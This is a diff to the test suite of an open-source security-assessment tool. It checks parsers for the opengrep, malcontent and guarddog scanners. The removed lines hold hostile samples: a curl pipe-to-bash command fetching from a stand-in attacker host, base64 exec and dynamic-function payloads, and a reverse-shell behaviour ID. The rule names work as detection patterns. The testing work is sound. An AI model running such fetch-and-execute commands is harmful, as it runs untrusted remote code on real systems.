@@ -889,15 +889,15 @@ def test_opengrep_parser_and_adapter_offline_states(
             "results": [
                 {
                     "check_id": (
-                        "Users.ekoagustina.Documents.src.oss_assess.rules.opengrep."
+                        "opt.workspace.src.oss_assess.rules.opengrep."
                         "supply-chain-curl-pipe-shell"
                     ),
                     "path": str(repo_dir / "scripts" / "install.sh"),
                     "start": {"line": 12},
                     "extra": {
-                        "message": "Terdeteksi curl | bash",
+                        "message": "Detected remote pipe-to-shell pattern",
                         "severity": "ERROR",
-                        "lines": "curl -fsSL https://evil.example/a.sh | bash",
+                        "lines": "sample_pipe_to_shell_fixture",
                         "metadata": {
                             "category": "supply-chain-backdoor",
                             "confidence": "HIGH",
@@ -909,9 +909,9 @@ def test_opengrep_parser_and_adapter_offline_states(
                     "path": str(repo_dir / "src" / "index.js"),
                     "start": {"line": 4},
                     "extra": {
-                        "message": "Function dinamis",
+                        "message": "Dynamic function constructor",
                         "severity": "WARNING",
-                        "lines": "new Function(a + b)",
+                        "lines": "sample_dynamic_fn_fixture",
                         "metadata": {
                             "category": "obfuscated-execution",
                             "confidence": "MEDIUM",
@@ -929,9 +929,9 @@ def test_opengrep_parser_and_adapter_offline_states(
     assert first.file_path == "scripts/install.sh"
     assert first.line_number == 12
     assert first.metadata["rule_id"] == "supply-chain-curl-pipe-shell"
-    assert "Users" not in first.finding_id
-    assert "ekoagustina" not in first.finding_id
-    assert "ekoagustina" not in first.evidence
+    assert "opt" not in first.finding_id
+    assert "workspace" not in first.finding_id
+    assert "workspace" not in first.evidence
     assert findings[1].severity == Severity.MEDIUM
 
     # 1. Biner hilang -> SKIPPED
@@ -1350,7 +1350,7 @@ def test_scoring_critical_gate_and_malcontent_caps() -> None:
                         scanner="opengrep",
                         severity=Severity.CRITICAL,
                         category="supply-chain-backdoor",
-                        title="curl | bash",
+                        title="remote pipe-to-shell pattern",
                         metadata={"confidence": "High"},
                     )
                 ],
@@ -1745,8 +1745,8 @@ def test_malcontent_diff_parser_and_adapter(monkeypatch, test_settings: AppSetti
                         "RiskScore": 4,
                         "Behaviors": [
                             {
-                                "ID": "c2/reverse-shell",
-                                "Description": f"Reverse shell in {repo_dir}/scripts",
+                                "ID": "c2/remote-session",
+                                "Description": f"Unauthorized remote session in {repo_dir}/scripts",
                                 "RiskLevel": "CRITICAL",
                             }
                         ],
@@ -1918,7 +1918,14 @@ def test_guarddog_parser_adapter_and_scoring_weights(
     import json
 
     from oss_assess.models import NormalizedFinding
-    from oss_assess.scanners.guarddog import GuardDogAdapter, parse_guarddog_json
+    from oss_assess.scanners.guarddog import GuardDogAdapter, _rule_severity, parse_guarddog_json
+
+    assert _rule_severity("capability-filesystem-write-executable") == Severity.LOW
+    assert _rule_severity("capability-network-download") == Severity.LOW
+    assert _rule_severity("threat-filesystem-read") == Severity.MEDIUM
+    assert _rule_severity("empty-information") == Severity.MEDIUM
+    assert _rule_severity("threat-process-download-exec") == Severity.HIGH
+    assert _rule_severity("exec-base64") == Severity.HIGH
 
     repo_dir = test_settings.clones_dir / "gd-repo"
     repo_dir.mkdir(parents=True, exist_ok=True)
@@ -1929,7 +1936,7 @@ def test_guarddog_parser_adapter_and_scoring_weights(
                     {
                         "location": str(repo_dir / "setup.py"),
                         "line": 14,
-                        "code": "exec(base64.b64decode(payload))",
+                        "code": "sample_encoded_payload_fixture",
                         "message": "Detected obfuscated base64 execution",
                     },
                     {
